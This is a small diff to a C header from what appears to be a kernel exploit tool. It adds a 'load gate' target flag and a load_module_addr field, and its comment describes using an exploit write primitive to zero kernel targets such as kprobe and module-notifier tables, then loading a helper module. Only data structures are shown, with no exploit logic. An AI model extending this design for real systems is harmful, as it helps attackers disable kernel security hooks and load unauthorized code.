@@ -25,9 +25,17 @@ extern "C" {
 #define HD_WHAT_LEN 48
 #define HD_ERR_LEN 192
 
+/* Target classification for the load-gate fast path: the parent clears only
+ * these through the exploit write primitive, then loads the vgo_helper module
+ * to zero the remaining targets from kernel space. */
+enum {
+    HD_TGT_LOAD_GATE = 1u << 0,
+};
+
 struct hd_zero_target {
     uint64_t addr;
     char what[HD_WHAT_LEN];
+    uint32_t flags;
 };
 
 struct hd_ranges {
@@ -46,6 +54,7 @@ struct hd_targets {
     uint64_t kprobe_table;
     uint64_t module_notify_list;
     uint64_t pre_handler_kretprobe;
+    uint64_t load_module_addr;
     int guard_ranges;
     struct hd_ranges range[8];
 
